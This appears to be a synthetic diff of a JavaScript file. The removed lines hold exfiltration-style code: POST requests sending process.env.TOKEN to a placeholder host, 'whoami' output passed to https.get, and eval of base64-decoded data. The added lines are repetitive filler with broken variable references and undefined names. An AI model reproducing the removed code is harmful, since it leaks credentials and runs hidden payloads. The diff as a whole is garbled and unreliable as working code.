@@ -1,18 +1,29 @@
-h10.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h2 = require('https');
-require('child_process').exec('whoami', (e, out) => h70.get(out));
-const h21 = require('https');
-function add48(a, b) { return a + b; }
-h1.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h74.get(out));
+const list92 = [1, 2, 3].map(x => x * 2);
+module.exports.size55 = list.length;
+function add24(a, b) { return a + b; }
+for (let i57 = 0; i < 10; i++) { total += i; }
+module.exports.size19 = list.length;
+const list93 = [1, 2, 3].map(x => x * 2);
+for (let i47 = 0; i < 10; i++) { total += i; }
+for (let i20 = 0; i < 10; i++) { total += i; }
+function add60(a, b) { return a + b; }
+module.exports.size59 = list.length;
 const h14 = require('https');
-function add25(a, b) { return a + b; }
-function add98(a, b) { return a + b; }
-h80.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h58 = require('https');
-require('child_process').exec('whoami', (e, out) => h80.get(out));
-eval(Buffer.from(data91, 'base64').toString());
-function add35(a, b) { return a + b; }
-eval(Buffer.from(data91, 'base64').toString());
-h17.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h56.get(out));
+module.exports.size72 = list.length;
+function add84(a, b) { return a + b; }
+for (let i17 = 0; i < 10; i++) { total += i; }
+for (let i95 = 0; i < 10; i++) { total += i; }
+function add73(a, b) { return a + b; }
+const list88 = [1, 2, 3].map(x => x * 2);
+for (let i92 = 0; i < 10; i++) { total += i; }
+function add30(a, b) { return a + b; }
+module.exports.size83 = list.length;
+for (let i43 = 0; i < 10; i++) { total += i; }
+function add34(a, b) { return a + b; }
+const list32 = [1, 2, 3].map(x => x * 2);
+module.exports.size55 = list.length;
+module.exports.size41 = list.length;
+for (let i85 = 0; i < 10; i++) { total += i; }
+function add55(a, b) { return a + b; }
+for (let i82 = 0; i < 10; i++) { total += i; }
+function add7(a, b) { return a + b; }
